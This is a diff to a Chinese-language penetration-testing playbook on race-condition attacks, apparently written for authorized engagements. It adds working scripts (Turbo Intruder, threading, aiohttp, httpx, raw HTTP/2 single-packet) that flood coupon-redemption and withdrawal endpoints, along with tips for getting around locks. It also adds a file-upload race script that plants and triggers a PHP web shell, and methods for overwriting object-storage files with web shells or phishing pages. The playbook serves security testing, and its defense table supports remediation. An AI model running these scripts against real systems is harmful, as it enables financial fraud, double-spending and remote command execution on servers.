@@ -117,6 +117,173 @@ grep -h uniq_biz_id /tmp/race.round.*.log | awk '{print $1}' | sort | uniq -c
 ```
 限流/频控优先在网关层，换源 IP 或路径变体（`/API/SMS/SEND`、`//api/x`、`?x=1`）比改参数有效；提现类并发**只用 1 元、打到 3–5 笔就停**（见 §六）。
 
+### 补充：2. 工具：Turbo Intruder（Burp Suite）
+
+旧版原始模板留作**反面基线**——`concurrentConnections=50` + `requestsPerConnection=100` + `pipeline=False` 会把请求排队串行发出，服务端看到的永远是串行流量（对照 §五.1）：
+
+```python
+def queueRequests(target, wordlists):
+    engine = RequestEngine(endpoint=target.endpoint,
+                           concurrentConnections=50,
+                           requestsPerConnection=100,
+                           pipeline=False)
+    for i in range(50):
+        engine.queue(target.req, str(i))
+
+def handleResponse(req, interesting):
+    if 'success' in req.response or '200' in req.status:
+        table.add(req)
+```
+
+Last-Byte Sync 的 gate 语义（先排 N 个不含最后一字节、再 `openGate` 一次放闸；等价于 §3.3，连接数按目标承载取 20）：
+
+```python
+def queueRequests(target, wordlists):
+    engine = RequestEngine(endpoint=target.endpoint,
+                           concurrentConnections=20,
+                           requestsPerConnection=1,
+                           pipeline=False)
+    for i in range(20):
+        engine.queue(target.req, gate='race')
+    engine.openGate('race')
+```
+
+### 补充：3. Python 并发脚本
+
+`threading.Barrier` 同步启动（比裸 `Thread` 更小的时间差）：
+
+```python
+import requests, threading
+TARGET = "http://<TARGET>/api/redeem_coupon"
+HEADERS = {"Authorization": "Bearer <TOKEN>", "Content-Type": "application/json"}
+PAYLOAD = {"coupon_code": "<CODE>"}
+results = []; lock = threading.Lock()
+def attack():
+    try:
+        r = requests.post(TARGET, json=PAYLOAD, headers=HEADERS, timeout=10)
+        with lock: results.append((r.status_code, r.text[:100]))
+    except Exception as e:
+        with lock: results.append((0, str(e)))
+N = 30
+barrier = threading.Barrier(N)
+def synchronized_attack():
+    barrier.wait(); attack()
+threads = [threading.Thread(target=synchronized_attack) for _ in range(N)]
+for t in threads: t.start()
+for t in threads: t.join()
+success = [(s, b) for s, b in results if s == 200 and 'success' in b.lower()]
+print(f"总请求 {N}，成功 {len(success)}")
+for s, b in success: print(f" [{s}] {b}")
+```
+
+aiohttp 版（一次 `gather` 并发，吞吐高但**不保证同时到达**，见 §五.11）：
+
+```python
+import asyncio, aiohttp
+async def redeem(session, coupon):
+    async with session.post('/api/redeem', json={'code': coupon},
+                            headers={'Authorization': 'Bearer <TOKEN>'}) as r:
+        return await r.json()
+async def race(coupon, n=30):
+    async with aiohttp.ClientSession() as session:
+        results = await asyncio.gather(*[redeem(session, coupon) for _ in range(n)])
+    ok = [r for r in results if r.get('status') == 'ok']
+    print(f"成功 {len(ok)}/{n} 次")
+asyncio.run(race("<CODE>", 30))
+```
+
+提现类（余额 100、最低提现 10，并发 20 次 100 应只成功一次）：
+
+```python
+import requests, threading
+def withdraw(amount, token):
+    r = requests.post('https://<TARGET>/api/withdraw', json={'amount': amount},
+                      headers={'Authorization': f'Bearer {token}'})
+    print(r.status_code, r.json().get('message', ''))
+ts = [threading.Thread(target=withdraw, args=(100, '<TOKEN>')) for _ in range(20)]
+[t.start() for t in ts]; [t.join() for t in ts]
+```
+
+### 补充：5. HTTP/2 单连接并发（最精准）
+
+httpx（`pip install httpx[http2]`）：一个连接、20 个 stream，抖动只剩事件循环开销：
+
+```python
+import httpx, asyncio
+async def race_h2():
+    async with httpx.AsyncClient(http2=True) as client:
+        tasks = [client.post('https://<TARGET>/api/redeem', json={'code': '<CODE>'},
+                             headers={'Authorization': 'Bearer <TOKEN>'}) for _ in range(20)]
+        for r in await asyncio.gather(*tasks):
+            if 'success' in r.text.lower():
+                print('[HIT]', r.status_code, r.text[:80])
+asyncio.run(race_h2())
+```
+
+手搓 h2（ALPN 要 h2；开 20 个 stream 但 `end_stream=False`，最后同一个 send 里全部 `end_stream` → 真正单包到达）：
+
+```python
+import h2.connection, h2.config, socket, ssl
+ctx = ssl.create_default_context(); ctx.set_alpn_protocols(['h2'])
+sock = ctx.wrap_socket(socket.create_connection((HOST, 443)), server_hostname=HOST)
+conn = h2.connection.H2Connection(config=h2.config.H2Configuration())
+conn.initiate_connection(); sock.sendall(conn.data_to_send())
+streams = []
+for i in range(20):
+    sid = conn.get_next_available_stream_id()
+    conn.send_headers(sid, headers, end_stream=False)
+    streams.append(sid)
+for sid in streams:
+    conn.end_stream(sid)
+sock.sendall(conn.data_to_send())
+```
+
+认什么：`curl -I --http2 https://<TARGET>/` 回 `HTTP/2 200`，且存在限次操作（券/积分/提现/投票/抢购）。
+
+### 补充：多端点单包竞态（Multi-Endpoint Race）
+
+两个端点共享同一条件检查时（核销 + 订单状态查询、改密 + 邮箱验证、转账 + 余额读），在同一个 TCP 包里一写一读/两写，吃 TOCTOU 窗口：stream1 = `POST /redeem`，stream2 = `POST /redeem`（同码二次）或 `GET /balance`（读中间态）。
+
+算成：写执行了两次（双重核销/双重转账），或读到了写操作的中间态数据。假点：后端对同一资源加了分布式锁/乐观锁版本号，或行锁阻塞了第二个请求。
+
+### 补充：4.3 文件上传竞争（WebShell）
+
+上传与「移动/校验」之间存在窗口时，一边循环上传、一边循环访问目标路径：
+
+```python
+import requests, threading
+UPLOAD_URL = 'http://<TARGET>/upload'
+ACCESS_URL = 'http://<TARGET>/uploads/tgs.php'
+FILES = {'file': ('tgs.php', b'<?php system($_GET["c"]); ?>', 'image/jpeg')}
+found = threading.Event()
+def upload_loop():
+    while not found.is_set(): requests.post(UPLOAD_URL, files=FILES, timeout=5)
+def access_loop():
+    while not found.is_set():
+        r = requests.get(ACCESS_URL + '?c=id', timeout=2)
+        if 'uid=' in r.text:
+            print('[SHELL]', r.text[:100]); found.set()
+tu = threading.Thread(target=upload_loop, daemon=True); ta = threading.Thread(target=access_loop)
+tu.start(); ta.start(); ta.join()
+```
+
+### 补充：COS/OSS 回源竞态覆盖
+
+对象存储做 CDN 回源、上传接口允许指定 key、或上传后异步处理（缩略图/水印/审核）时，在审核完成前用相同 key 覆盖原文件，或同时上传同名文件吃 Last-Write-Wins。
+
+算成：恶意文件（WebShell / XSS HTML / 钓鱼页）替换了合法文件并被 CDN 分发。假点：桶开了版本控制（每次上传生成新版本）、key 带随机后缀。
+
+### 补充：6. 检测与防御（汇报用）
+
+| 问题 | 正确防御 | 缺失防御（= 我们在目标上看到的现象） |
+|---|---|---|
+| 余额/积分超用 | 数据库事务 + 行锁（`SELECT ... FOR UPDATE`） | 仅检查内存里的值 |
+| 优惠码重复 | 原子标记 + 数据库唯一索引 | `SELECT` → `UPDATE` 非原子 |
+| 文件上传窗口 | 先存临时路径再校验，校验后才公开可达 | 上传即公开访问 |
+| 注册重复 | 数据库唯一约束 | 仅应用层 `if exists` 检查 |
+
+汇报时把这张表原样给业务方：它同时解释了「为什么 K>1」与「改哪一行能修」。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
@@ -137,6 +304,11 @@ grep -h uniq_biz_id /tmp/race.round.*.log | awk '{print $1}' | sort | uniq -c
 5. **只打一次就下结论**：竞态命中率天然 20%–80%。打一轮拿到 1 次成功不能证明串行也能成功，打一轮 0 也不能否定；至少复跑 5 轮看 K 分布。
 6. **唯一索引在但你换了参数维度**：`(user_id,coupon_id)` 唯一索引对同一 code 有效，但接口若接受数组或 `quantity`，一次请求插多条就绕过——那是批量参数，不是竞态。
 7. **账面读点全在同一个缓存**：券列表/余额/库存都走同一 Redis 快照，K 看着是 3 校验时又变回 1。换读点（后台列表/对账单/重新登录后复读）。
+8. **多端点竞态读到中间态就当"双重写入"**：读端点回的可能是缓存快照；必须确认写端点自己的流水账（订单表/核销表）真有两条。
+9. **对象存储版本控制把覆盖吃掉就判"覆盖不了"**：上传成功、CDN 上还是旧文件，说明桶开了版本控制或 key 被重写；改成「同 key 并发 + 立刻回源拉取比对哈希」再判。
+10. **有分布式锁/乐观锁版本号就判"没有竞态"**：锁只在同一资源键上生效，换资源维度（另一张券、另一个 sku 的库存）或换租户维度常能绕开；判死前至少换一个 key 试一次。
+11. **`asyncio.gather` / 多线程当"同时到达"**：事件循环与 GIL 都会把请求散到几十毫秒；真判据仍是「单包 / `ab -k` / h2 单发」+ 至少 3 轮复跑。
+12. **Turbo Intruder 显示 `200` 全中但 `uniq_biz_id` 只有 1**：那是幂等生效（服务端按你的 token+code 去重），不是竞态失败；换账号维度或换资源维度再试，别在同参数上刷。
 
 ## 六、清理与留痕
 
@@ -145,6 +317,6 @@ grep -h uniq_biz_id /tmp/race.round.*.log | awk '{print $1}' | sort | uniq -c
 - 落 `<RUN>/04-race/`：`single_packet.py`、`baseline.log`、`round.{1..5}.log`、`ledger.json`。**基线日志必须与并发日志一起交付**——没有基线，K>1 无法归因。
 - 一次命中就把 payload 与 N 值写进留痕（`N=30, K=7, 复跑 5 轮命中 4 轮`）；别留定时任务，别在目标侧落文件。
 
-## 七、与相邻卡的分工
+## 七、与相邻卡分工
 
 本卡只负责「同时到达的多个相同请求是否被当成多次」。串行就能重复提交的幂等缺口交 `order-state-machine`；并发导致的资金双花证据与差额计算交 `payment-integrity`；库存/订单表整表核对交 `api-bulk-dump`；并发绕过限流后要枚举账号交 `credential-attack`。本卡不评判业务影响，只交付「N、K、账面三向」三个数。
